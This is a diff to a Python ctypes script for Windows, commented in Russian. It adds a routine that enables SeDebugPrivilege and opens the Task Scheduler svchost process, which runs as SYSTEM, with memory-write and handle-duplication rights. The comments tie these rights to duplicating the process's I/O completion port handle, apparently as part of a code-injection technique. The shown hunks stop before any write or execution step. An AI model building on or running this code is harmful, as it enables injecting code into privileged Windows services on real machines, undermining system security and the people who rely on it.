@@ -24,9 +24,14 @@ import subprocess
 import sys
 import time
 
+sys.stdout.reconfigure(encoding="utf-8", errors="replace")
+sys.stderr.reconfigure(encoding="utf-8", errors="replace")
+
 # kernel32/ntdll и структуры, нужные для NtOpenProcess и работы с памятью цели.
 k32 = ctypes.WinDLL("kernel32", use_last_error=True)
 ntdll = ctypes.WinDLL("ntdll")
+k32.GetCurrentProcess.restype = wt.HANDLE
+k32.CloseHandle.argtypes = [wt.HANDLE]
 
 
 class UNICODE_STRING(ctypes.Structure):
@@ -42,6 +47,49 @@ class OBJECT_ATTRIBUTES(ctypes.Structure):
 
 class CLIENT_ID(ctypes.Structure):
     _fields_ = [("UniqueProcess", wt.HANDLE), ("UniqueThread", wt.HANDLE)]
+
+
+def enable_debug_privilege():
+    """Включить SeDebugPrivilege в текущем процессе.
+
+    Без него NtOpenProcess к процессу под SYSTEM вернёт ACCESS_DENIED.
+    Запускать скрипт всё равно нужно от администратора.
+    """
+    advapi = ctypes.WinDLL("advapi32", use_last_error=True)
+
+    class LUID(ctypes.Structure):
+        _fields_ = [("LowPart", wt.DWORD), ("HighPart", wt.LONG)]
+
+    class LUID_AND_ATTRIBUTES(ctypes.Structure):
+        _fields_ = [("Luid", LUID), ("Attributes", wt.DWORD)]
+
+    class TOKEN_PRIVILEGES(ctypes.Structure):
+        _fields_ = [("PrivilegeCount", wt.DWORD), ("Privileges", LUID_AND_ATTRIBUTES * 1)]
+
+    advapi.OpenProcessToken.argtypes = [wt.HANDLE, wt.DWORD, ctypes.POINTER(wt.HANDLE)]
+    advapi.OpenProcessToken.restype = wt.BOOL
+    advapi.LookupPrivilegeValueW.argtypes = [wt.LPCWSTR, wt.LPCWSTR, ctypes.POINTER(LUID)]
+    advapi.LookupPrivilegeValueW.restype = wt.BOOL
+    advapi.AdjustTokenPrivileges.argtypes = [wt.HANDLE, wt.BOOL,
+                                             ctypes.POINTER(TOKEN_PRIVILEGES),
+                                             wt.DWORD, ctypes.c_void_p, ctypes.c_void_p]
+    advapi.AdjustTokenPrivileges.restype = wt.BOOL
+
+    token = wt.HANDLE(0)
+    if not advapi.OpenProcessToken(k32.GetCurrentProcess(), 0x28, ctypes.byref(token)):
+        return False
+    luid = LUID()
+    if not advapi.LookupPrivilegeValueW(None, "SeDebugPrivilege", ctypes.byref(luid)):
+        k32.CloseHandle(token)
+        return False
+    tp = TOKEN_PRIVILEGES()
+    tp.PrivilegeCount = 1
+    tp.Privileges[0].Luid = luid
+    tp.Privileges[0].Attributes = 0x2
+    ok = advapi.AdjustTokenPrivileges(token, False, ctypes.byref(tp), 0, None, None)
+    err = ctypes.get_last_error()
+    k32.CloseHandle(token)
+    return bool(ok) and err != 1300
 
 
 # Прототипы: без argtypes/restype ctypes на x64 может испортить handle/размер.
@@ -138,6 +186,8 @@ print("портов в svchost:", [hex(h) for h in ports])
 # 3. 0x478 = QUERY_INFORMATION (0x400) | DUP_HANDLE (0x40) |
 #    VM_WRITE (0x20) | VM_READ (0x10) | VM_OPERATION (0x8).
 #    DUP_HANDLE нужен, чтобы продублировать хэндл чужого IOCP.
+print("svchost Schedule PID:", pid)
+print("SeDebugPrivilege:", "OK" if enable_debug_privilege() else "не включилась")
 hproc, st = nt_open(pid, 0x478)
 if not hproc:
     sys.exit(1)
